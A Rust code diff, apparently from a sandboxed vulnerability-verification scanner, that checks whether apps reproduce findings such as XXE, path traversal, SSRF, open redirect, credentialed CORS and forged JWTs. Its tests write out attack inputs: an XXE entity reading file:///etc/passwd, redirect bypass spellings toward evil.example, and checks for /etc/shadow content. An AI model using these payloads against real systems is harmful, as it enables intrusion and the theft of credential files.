+            headers.push(("Content-Type".to_owned(), XML_BODY_TYPES[0].to_owned()));
         }
         Entry::Body(name) => {
             if let (Some(field), Some(form)) = (name.as_deref(), probe.multipart.as_ref()) {
@@ -2876,6 +3559,44 @@ fn json_fields(fields: &[(String, String)]) -> String {
     out
 }
 
+/// The proof text an `/etc/shadow` read is named by: the root account's entry starts with it.
+pub(crate) const SHADOW_ROOT_PREFIX: &str = "root:";
+
+/// Does `body` carry the root entry of an `/etc/shadow` file: `root:`, a password field, then the
+/// six aging fields, digits or empty, each closed by a colon (`root:*:19675:0:99999:7:::`, or
+/// Alpine's `root:*::0:::::`)? `root:` alone is no proof: stylesheets write `:root:not(...)` and
+/// scripts `{root: el}`, and a not-found page whose CSS said `:root:not(` once passed for the file.
+pub(crate) fn contains_shadow_root_entry(body: &str) -> bool {
+    body.match_indices(SHADOW_ROOT_PREFIX).any(|(at, prefix)| {
+        let rest = &body[at + prefix.len()..];
+        let Some(end) = rest.find(':') else {
+            return false;
+        };
+        if rest[..end]
+            .chars()
+            .any(|c| c.is_whitespace() || "\"'<>(){}[];,".contains(c))
+        {
+            return false;
+        }
+        let mut fields = rest[end + 1..].split(':');
+        (0..6).all(|_| {
+            fields
+                .next()
+                .is_some_and(|field| field.bytes().all(|byte| byte.is_ascii_digit()))
+        }) && fields.next().is_some()
+    })
+}
+
+/// Is the fixed proof text `expected` in `body`? The `/etc/shadow` proof needs the whole root
+/// entry (see [`contains_shadow_root_entry`]); any other text is matched as it is.
+pub(crate) fn contains_proof_text(body: &str, expected: &str) -> bool {
+    if expected == SHADOW_ROOT_PREFIX {
+        contains_shadow_root_entry(body)
+    } else {
+        body.contains(expected)
+    }
+}
+
 /// Did the app reproduce the finding, given what the sandbox observed for one attempt: the
 /// response body, whether the written-marker file appeared, and whether the marker service was
 /// reached.
@@ -2888,17 +3609,118 @@ pub fn reproduced(
 ) -> bool {
     match &attempt.signal {
         Signal::InResponse => response_contains_canary(response_body, &canary.token),
-        Signal::ResponseContains(expected) | Signal::ComputedResponse { expected, .. } => {
-            response_body.contains(expected)
-        }
+        Signal::ResponseContains(expected) => contains_proof_text(response_body, expected),
+        Signal::ComputedResponse { expected, .. } => response_body.contains(expected),
+        // The decoded bytes must be the named file's own: `/etc/passwd`'s root entry is fixed, and
+        // `root:` alone is the shadow proof's prefix, not text only that file holds.
         Signal::Base64FileRead {
+            path,
             encoded_prefix,
             decoded_prefix,
-            ..
-        } => response_body.contains(encoded_prefix) || response_body.contains(decoded_prefix),
+        } => {
+            response_body.contains(encoded_prefix)
+                || match path.as_str() {
+                    "/etc/passwd" => response_body.contains("root:x:0:0:root:"),
+                    _ => contains_proof_text(response_body, decoded_prefix),
+                }
+        }
         Signal::FileWritten(_) => marker_file_exists,
         Signal::ServiceReached(_) | Signal::CommandOutputReached(_) => service_reached,
+        Signal::RedirectsTo(host) => redirects_to(response_body, host),
+        Signal::CrossOriginCredentialed(origin) => grants_with_credentials(response_body, origin),
+        // Timing or a differential between requests, not one body: judged where the request is
+        // driven.
+        Signal::SlowResponse { .. }
+        | Signal::InheritedMember { .. }
+        | Signal::PersistedFields { .. }
+        | Signal::ServedUpload { .. }
+        | Signal::ForgedTokenAccepted { .. } => false,
     }
+}
+
+/// Whether response headers (one per line) grant exactly `origin` with credentials.
+pub(crate) fn grants_with_credentials(headers: &str, origin: &str) -> bool {
+    let header = |wanted: &str| {
+        headers.lines().find_map(|line| {
+            let (name, value) = line.split_once(':')?;
+            name.trim()
+                .eq_ignore_ascii_case(wanted)
+                .then(|| value.trim().to_owned())
+        })
+    };
+    header("access-control-allow-origin")
+        .is_some_and(|granted| granted.eq_ignore_ascii_case(origin))
+        && header("access-control-allow-credentials")
+            .is_some_and(|value| value.eq_ignore_ascii_case("true"))
+}
+
+/// Whether response headers (one per line, as `curl --dump-header` or the verifier writes them)
+/// carry a `Location` that leaves the app for `host`.
+pub(crate) fn redirects_to(headers: &str, host: &str) -> bool {
+    headers.lines().any(|line| {
+        let Some((name, value)) = line.split_once(':') else {
+            return false;
+        };
+        name.trim().eq_ignore_ascii_case("location")
+            && redirect_host(value).is_some_and(|target| target.eq_ignore_ascii_case(host))
+    })
+}
+
+/// The host a browser goes to when a response from this app redirects to `location`, when that
+/// host is not the app's own: `//evil.example/x`, `/\evil.example`, `https://evil.example`,
+/// `https:/\evil.example`. A relative path stays on the app (None). Follows the URL Standard's
+/// parsing for special schemes: tabs and newlines are dropped, `\` counts as `/`, any number of
+/// slashes may follow the scheme, and user information before `@` is not the host.
+pub(crate) fn redirect_host(location: &str) -> Option<String> {
+    let cleaned: String = location
+        .trim_matches(|c: char| c <= ' ')
+        .chars()
+        .filter(|c| !matches!(c, '\t' | '\n' | '\r'))
+        .collect();
+    let scheme_end = cleaned.find(':').filter(|&end| {
+        let scheme = &cleaned[..end];
+        scheme.starts_with(|c: char| c.is_ascii_alphabetic())
+            && scheme
+                .chars()
+                .all(|c| c.is_ascii_alphanumeric() || matches!(c, '+' | '-' | '.'))
+    });
+    let authority_and_rest = match scheme_end {
+        Some(end) => {
+            let scheme = cleaned[..end].to_ascii_lowercase();
+            if scheme != "http" && scheme != "https" {
+                return None;
+            }
+            let rest = &cleaned[end + 1..];
+            // `http:path` on an `http` page is a relative path; with slashes, or on another scheme,
+            // the authority follows.
+            if scheme == "http" && !rest.starts_with(['/', '\\']) {
+                return None;
+            }
+            rest.trim_start_matches(['/', '\\'])
+        }
+        None => {
+            let rest = cleaned.as_str();
+            let mut chars = rest.chars();
+            let first = chars.next();
+            let second = chars.next();
+            if !(matches!(first, Some('/' | '\\')) && matches!(second, Some('/' | '\\'))) {
+                return None;
+            }
+            rest.trim_start_matches(['/', '\\'])
+        }
+    };
+    let authority = authority_and_rest
+        .split(['/', '\\', '?', '#'])
+        .next()
+        .unwrap_or_default();
+    let host_port = authority.rsplit('@').next().unwrap_or_default();
+    let host = if let Some(inner) = host_port.strip_prefix('[') {
+        inner.split(']').next().unwrap_or_default()
+    } else {
+        host_port.split(':').next().unwrap_or_default()
+    };
+    let host = host.trim_end_matches('.').to_ascii_lowercase();
+    (!host.is_empty()).then_some(host)
 }
 
 /// Whether an HTTP response carries the planted file contents. Most handlers return the canary as
@@ -3565,6 +4387,75 @@ mod tests {
     }
 
     #[test]
+    fn a_replay_can_carry_a_fresh_marker_token_everywhere_the_winner_carried_its_own() {
+        let token = "18eea79857b5405701c5382-1";
+        let verified = Attempt {
+            verb: "POST",
+            target: format!("/api/websites?probe=http%3A%2F%2Fjss-marker%2F{token}"),
+            body: Some(format!("{{\"url\":\"http://jss-marker/{token}\"}}")),
+            headers: vec![("X-Ref".to_owned(), format!("http://jss-marker/{token}"))],
+            signal: Signal::ServiceReached(token.to_owned()),
+        };
+        let fresh = with_fresh_service_token(&verified, "18eea79857b5405701c5382x7z").unwrap();
+        for text in [
+            &fresh.target,
+            fresh.body.as_ref().unwrap(),
+            &fresh.headers[0].1,
+        ] {
+            assert!(text.contains("18eea79857b5405701c5382x7z"), "{text}");
+            assert!(!text.contains(token), "{text}");
+        }
+        assert_eq!(
+            fresh.signal,
+            Signal::ServiceReached("18eea79857b5405701c5382x7z".to_owned())
+        );
+        let mut unrelated = verified.clone();
+        unrelated.target = "/x".to_owned();
+        unrelated.body = None;
+        unrelated.headers.clear();
+        assert!(with_fresh_service_token(&unrelated, "t").is_none());
+    }
+
+    #[test]
+    fn a_path_borne_ssrf_gets_an_ordinary_path_as_its_fixed_upstream_control() {
+        let token = "18eea79857b5405701c5382-1";
+        let verified = |target: String| Attempt {
+            verb: "GET",
+            target,
+            body: None,
+            headers: vec![("Accept".to_owned(), "*/*".to_owned())],
+            signal: Signal::ServiceReached(token.to_owned()),
+        };
+        // A protocol-relative path that replaced the hard-coded upstream host.
+        let benign = fixed_upstream_benign_from_verified_ssrf(
+            &verified(format!("//jss-marker/{token}?alt=json")),
+            "jsspector-benign",
+        )
+        .unwrap();
+        assert_eq!(benign.target, "/jsspector-benign?alt=json");
+        assert_eq!(
+            benign.headers,
+            vec![("Accept".to_owned(), "*/*".to_owned())]
+        );
+        assert_eq!(benign.signal, Signal::InResponse);
+        // An absolute-form request-target sent to a load balancer.
+        let benign = fixed_upstream_benign_from_verified_ssrf(
+            &verified(format!("http://jss-marker/{token}")),
+            "/jsspector-benign",
+        )
+        .unwrap();
+        assert_eq!(benign.target, "/jsspector-benign");
+        // A URL carried in a parameter has a harmless URL to substitute instead.
+        let parameter = verified(format!("/api/read?url=http%3A%2F%2Fjss-marker%2F{token}"));
+        assert!(fixed_upstream_benign_from_verified_ssrf(&parameter, "x").is_none());
+        assert!(benign_from_verified_ssrf(&parameter, "http://public/x").is_some());
+        // An ordinary path that never carried the attacker's authority is not one.
+        let mut other = verified("//cdn.example/asset".to_owned());
+        other.signal = Signal::ServiceReached(token.to_owned());
+        assert!(fixed_upstream_benign_from_verified_ssrf(&other, "x").is_none());
+    }
+
+    #[test]
     fn an_appended_file_canary_is_human_readable_in_every_json_field() {
         let canary = Canary::new("18eb-example".to_owned());
         let document: serde_json::Value =
@@ -3713,6 +4604,51 @@ mod tests {
         assert!(body.contains("\"limit\":5"), "{body}");
     }
 
+    #[test]
+    fn a_climbed_read_has_an_absolute_variant_placed_the_same_way() {
+        let canary = Canary::new("jsstest".to_owned());
+        for (path, entry, carried) in [
+            (
+                "/photos/original/{id}",
+                Entry::PathParam("id".to_owned()),
+                "/photos/original/",
+            ),
+            ("/file", Entry::Query("name".to_owned()), "/file?"),
+        ] {
+            let p = probe(VulnClass::PathTraversal, path, entry);
+            let oracles = read_oracle(&p, &canary, 1);
+            let climbed = oracles
+                .iter()
+                .find(|oracle| oracle.present_value.starts_with("../"))
+                .expect("a climbing read oracle");
+            let variant = absolute_read_variant(&p, climbed).expect("an absolute variant");
+            assert!(!variant.present_value.contains(".."), "{variant:?}");
+            assert_eq!(
+                variant.present_value,
+                format!("/{}", climbed.present_value.trim_start_matches("../"))
+            );
+            assert!(variant.absent_value.starts_with('/') && !variant.absent_value.contains(".."));
+            assert!(
+                variant.present.target.starts_with(carried),
+                "{}",
+                variant.present.target
+            );
+            assert!(
+                !variant.present.target.contains(".."),
+                "{}",
+                variant.present.target
+            );
+            assert_eq!(variant.proof, climbed.proof);
+            // An oracle that never climbed has nothing to rewrite.
+            let absolute = oracles
+                .iter()
+                .find(|oracle| oracle.present_value.starts_with('/'));
+            if let Some(absolute) = absolute {
+                assert!(absolute_read_variant(&p, absolute).is_none());
+            }
+        }
+    }
+
     fn probe(class: VulnClass, path: &str, entry: Entry) -> Probe {
         Probe {
             method: Method::Get,
@@ -3757,6 +4693,7 @@ mod tests {
             text_wrap: None,
             mcp: None,
             element_body: None,
+            token_forge: None,
         }
     }
 
@@ -5757,6 +6694,37 @@ mod tests {
             false
         ));
         assert!(!reproduced(&encoded_file, &canary, "nothing", false, false));
+        // A page whose stylesheet says `:root:` is not the shadow file, read or decoded.
+        let styled = r#"<style>:root:not([data-theme="light"]){--ink:#e9e9e9}</style>"#;
+        assert!(!reproduced(&encoded_file, &canary, styled, false, false));
+        let shadow = Attempt {
+            signal: Signal::ResponseContains(SHADOW_ROOT_PREFIX.to_owned()),
+            ..in_response.clone()
+        };
+        assert!(!reproduced(&shadow, &canary, styled, false, false));
+        assert!(reproduced(
+            &shadow,
+            &canary,
+            "root:*:20000:0:99999:7:::\nbin:*:20000:0:99999:7:::",
+            false,
+            false
+        ));
+        let encoded_passwd = Attempt {
+            signal: Signal::Base64FileRead {
+                path: "/etc/passwd".to_owned(),
+                encoded_prefix: "cm9vdDo".to_owned(),
+                decoded_prefix: "root:".to_owned(),
+            },
+            ..in_response.clone()
+        };
+        assert!(reproduced(
+            &encoded_passwd,
+            &canary,
+            "root:x:0:0:root:/root:/bin/bash",
+            false,
+            false
+        ));
+        assert!(!reproduced(&encoded_passwd, &canary, styled, false, false));
         let computed = Attempt {
             signal: Signal::ComputedResponse {
                 expected: "7654321".to_owned(),
@@ -5789,5 +6757,197 @@ mod tests {
             ..in_response
         };
         assert!(reproduced(&service, &canary, "", false, true));
+    }
+
+    fn content_type(attempt: &Attempt) -> Option<&str> {
+        attempt
+            .headers
+            .iter()
+            .find(|(name, _)| name.eq_ignore_ascii_case("Content-Type"))
+            .map(|(_, value)| value.as_str())
+    }
+
+    #[test]
+    fn a_forged_token_is_signed_like_any_hs256_token() {
+        // RFC 4231, test case 1.
+        let mac = hmac_sha256(&[0x0b; 20], b"Hi There");
+        let hex: String = mac.iter().map(|b| format!("{b:02x}")).collect();
+        assert_eq!(
+            hex,
+            "b0344c61d8db38535ca8afceaf0bf12b881dc200c9833da726e9376c2e32cff7"
+        );
+        let token = forge_token(&serde_json::json!({ "sub": "1" }), Some("s3cret"));
+        let parts: Vec<&str> = token.split('.').collect();
+        assert_eq!(parts.len(), 3);
+        assert!(
+            parts
+                .iter()
+                .all(|p| !p.contains('=') && !p.contains('+') && !p.contains('/'))
+        );
+        let unsigned = forge_token(&serde_json::json!({ "sub": "1" }), None);
+        assert!(unsigned.ends_with('.'));
+        assert_eq!(unsigned.split('.').count(), 3);
+    }
+
+    #[test]
+    fn a_redirect_target_resolves_to_the_host_a_browser_visits() {
+        for (location, host) in [
+            ("//evil.example/x", Some("evil.example")),
+            ("/\\evil.example", Some("evil.example")),
+            ("\\\\evil.example/", Some("evil.example")),
+            ("https://evil.example:8443/a?b", Some("evil.example")),
+            ("https:/\\evil.example", Some("evil.example")),
+            ("HTTPS://user:pass@Evil.Example./", Some("evil.example")),
+            ("  //evil.example", Some("evil.example")),
+            ("/\t/evil.example", Some("evil.example")),
+            ("https://[::1]:3000/", Some("::1")),
+            ("/login?next=//evil.example", None),
+            ("/jsspector", None),
+            ("dashboard", None),
+            ("http:relative", None),
+            ("javascript:alert(1)", None),
+            ("mailto:a@b.example", None),
+        ] {
+            assert_eq!(
+                redirect_host(location).as_deref(),
+                host,
+                "Location: {location:?}"
+            );
+        }
+        assert!(redirects_to(
+            "HTTP/1.1 302\nLocation: //tok.jss-foreign.invalid/\n",
+            "tok.jss-foreign.invalid"
+        ));
+        assert!(!redirects_to(
+            "HTTP/1.1 302\nLocation: /tok.jss-foreign.invalid/\n",
+            "tok.jss-foreign.invalid"
+        ));
+        assert!(!redirects_to(
+            "Content-Location: //tok.jss-foreign.invalid/\n",
+            "tok.jss-foreign.invalid"
+        ));
+    }
+
+    #[test]
+    fn an_open_redirect_is_tried_with_a_per_run_host_in_every_spelling_that_leaves_the_app() {
+        let canary = Canary::new("ABC123".to_owned());
+        let p = probe(
+            VulnClass::OpenRedirect,
+            "/login/done",
+            Entry::Query("next".to_owned()),
+        );
+        let attempts = attempts(&p, &canary, 1);
+        let host = "abc123.jss-foreign.invalid";
+        assert!(!attempts.is_empty());
+        assert!(
+            attempts
+                .iter()
+                .all(|a| a.signal == Signal::RedirectsTo(host.to_owned()))
+        );
+        let values: Vec<String> = attempts
+            .iter()
+            .filter_map(|a| a.target.split_once("next=").map(|(_, v)| v.to_owned()))
+            .collect();
+        for spelling in ["%2F%2Fabc123", "%2F%5Cabc123", "https%3A%2F%2Fabc123"] {
+            assert!(
+                values.iter().any(|v| v.starts_with(spelling)),
+                "{spelling} in {values:?}"
+            );
+        }
+        assert_eq!(benign(&p).target, "/login/done?next=%2Fjsspector");
+    }
+
+    #[test]
+    fn an_xxe_document_reads_a_file_through_an_external_entity() {
+        let canary = Canary::new("tok".to_owned());
+        let mut p = probe(VulnClass::Xxe, "/import", Entry::Body(None));
+        p.method = Method::Post;
+        let attempts = attempts(&p, &canary, 1);
+        // `/etc/passwd`, the planted canary and the marker URL, each under every XML content type.
+        assert_eq!(attempts.len(), 3 * XML_BODY_TYPES.len());
+        let first = &attempts[0];
+        assert_eq!(first.verb, "POST");
+        assert_eq!(first.target, "/import");
+        let body = first.body.as_deref().unwrap();
+        assert!(
+            body.starts_with("<?xml"),
+            "raw XML, never a JSON string: {body}"
+        );
+        assert!(body.contains("<!ENTITY jss SYSTEM \"file:///etc/passwd\">"));
+        assert!(body.contains("<jss>&jss;</jss>"));
+        assert_eq!(
+            first.signal,
+            Signal::ResponseContains("root:x:0:0:root:".to_owned())
+        );
+        let types: Vec<_> = attempts[..XML_BODY_TYPES.len()]
+            .iter()
+            .map(|a| content_type(a).unwrap())
+            .collect();
+        assert_eq!(types, XML_BODY_TYPES);
+        // The canary read is proved by the secret token, the blind form by the marker service.
+        let canary_read = &attempts[XML_BODY_TYPES.len()];
+        assert!(
+            canary_read
+                .body
+                .as_deref()
+                .unwrap()
+                .contains(&format!("file://{}", canary.planted_file()))
+        );
+        assert_eq!(canary_read.signal, Signal::InResponse);
+        let blind = attempts.last().unwrap();
+        assert!(
+            blind
+                .body
+                .as_deref()
+                .unwrap()
+                .contains(&canary.service_url(1))
+        );
+        assert_eq!(
+            blind.signal,
+            Signal::ServiceReached(canary.service_token(1))
+        );
+    }
+
+    #[test]
+    fn an_xxe_document_in_a_field_or_query_rides_there_encoded() {
+        let canary = Canary::new("tok".to_owned());
+        let mut field = probe(VulnClass::Xxe, "/feed", Entry::Body(Some("xml".to_owned())));
+        field.method = Method::Post;
+        let attempt = &attempts(&field, &canary, 1)[0];
+        assert_eq!(content_type(attempt), Some("application/json"));
+        let body: serde_json::Value =
+            serde_json::from_str(attempt.body.as_deref().unwrap()).unwrap();
+        assert!(body["xml"].as_str().unwrap().contains("file:///etc/passwd"));
+
+        let query = probe(VulnClass::Xxe, "/render", Entry::Query("doc".to_owned()));
+        let attempt = &attempts(&query, &canary, 1)[0];
+        assert!(attempt.target.starts_with("/render?doc="));
+        assert!(attempt.body.is_none());
+    }
+
+    #[test]
+    fn xxe_controls_send_a_document_without_a_dtd_in_the_same_shape() {
+        let mut p = probe(VulnClass::Xxe, "/import", Entry::Body(None));
+        p.method = Method::Post;
+        for control in [benign(&p), response_control(&p)] {
+            assert_eq!(control.body.as_deref(), Some(XXE_BENIGN_DOCUMENT));
+            assert_eq!(content_type(&control), Some("application/xml"));
+        }
+        assert!(!XXE_BENIGN_DOCUMENT.contains("<!"));
+        // The twin of the request that verified keeps its route and exact content type.
+        let canary = Canary::new("tok".to_owned());
+        let verified = attempts(&p, &canary, 1)
+            .into_iter()
+            .find(|a| content_type(a) == Some("text/plain"))
+            .unwrap();
+        let twin = benign_from_verified_xxe(&verified).unwrap();
+        assert_eq!(twin.target, verified.target);
+        assert_eq!(content_type(&twin), Some("text/plain"));
+        assert_eq!(twin.body.as_deref(), Some(XXE_BENIGN_DOCUMENT));
+        // A document inside a JSON field is no raw body: the probe's own control applies.
+        let mut field = probe(VulnClass::Xxe, "/feed", Entry::Body(Some("xml".to_owned())));
+        field.method = Method::Post;
+        let in_field = &attempts(&field, &canary, 1)[0];
+        assert!(benign_from_verified_xxe(in_field).is_none());
     }
 }
